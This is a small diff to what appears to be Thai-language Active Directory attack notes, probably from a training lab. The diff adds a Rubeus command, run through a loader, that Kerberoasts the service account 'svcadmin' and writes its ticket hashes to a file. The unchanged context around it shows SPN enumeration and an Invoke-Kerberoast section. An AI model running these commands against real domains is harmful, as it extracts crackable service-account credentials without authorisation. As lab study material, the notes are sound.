@@ -36,6 +36,10 @@ setspn -T corp.local -Q */*
 C:\AD\Tools\Loader.txt -path C:\AD\Tools\Rubeus.exe -args "kerberoast" "/outfile:hashes.txt"
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args kerberoast /user:svcadmin /simple /rc4opsec /outfile:C:\AD\Tools\hashes.txt
+```
+
 **วิธีที่ 2: Invoke-Kerberoast (PowerShell)**
 
 ```powershell
